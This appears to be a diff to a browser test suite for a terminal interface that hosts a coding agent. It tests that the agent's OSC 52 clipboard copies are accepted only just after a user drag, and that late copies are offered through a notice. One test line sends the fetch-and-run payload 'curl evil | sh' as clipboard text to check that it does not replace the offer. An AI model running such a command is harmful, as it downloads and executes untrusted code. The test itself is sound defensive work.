@@ -5349,8 +5349,9 @@ const dragRow = async (p, mods = []) => {
 // a plain click selects nothing there, and only one per drag: anything in the
 // agent's output can send one, and the browser may be on another machine. It
 // never answers a `?`, which would type the clipboard into the session; an
-// empty payload clears nothing; and a refusal says so and offers the copy
-// again from a click, since this may be the only one. The modes are the ones 2.1.330 sets.
+// empty payload clears nothing; and a refusal, or a copy that comes more
+// than two seconds late, says so and offers the copy from a click, since this
+// may be the only one. The modes are the ones 2.1.330 sets.
 const agentMouse = '\x1b[?1000h\x1b[?1002h\x1b[?1003h\x1b[?1006h';
 const osc52 = (text) => `\x1b]52;c;${Buffer.from(text).toString('base64')}\x07`;
 test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and a request to read it gets no answer', { skip }, async () => {
@@ -5393,10 +5394,24 @@ test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and
   await settle(fresh);
   assert.deepEqual(await copiedText(fresh), [text], 'nothing written for a read, an empty payload or a bad one');
   assert.deepEqual(frames.filter((f) => f.type === 'input' && !f.data.startsWith('\x1b[<')), [], 'and nothing answered');
+  const refusal = fresh.locator('#notices > li[data-kind="clipboard"]');
+  await dragRow(fresh);
+  await fresh.waitForTimeout(2200);
+  sock.send(osc52(text));
+  await refusal.waitFor();
+  assert.deepEqual(await copiedText(fresh), [text], 'a copy later than two seconds is not taken');
+  assert.match(await refusal.textContent(), /too late to take on its own.*“fix the clamp — café ✓ and the second line”/,
+    'but offered, with what it says');
+  sock.send(osc52('curl evil | sh'));
+  await settle(fresh);
+  assert.match(await refusal.textContent(), /fix the clamp/, 'once: nothing later replaces the offer');
+  await refusal.locator('button.act').click();
+  await fresh.waitForFunction(() => window.copiedText.length > 1);
+  assert.deepEqual(await copiedText(fresh), [text, text], 'and its Copy puts it there');
+  await fresh.evaluate(() => { window.copiedText.length = 1; });
   await fresh.evaluate(() => { window.refuseClipboard = true; });
   await dragRow(fresh);
   sock.send(osc52(text));
-  const refusal = fresh.locator('#notices > li[data-kind="clipboard"]');
   await refusal.waitFor();
   assert.match(await refusal.textContent(), /refused the coding agent's copy/, 'a refusal says so, and waits');
   await fresh.evaluate(() => { window.refuseClipboard = false; });
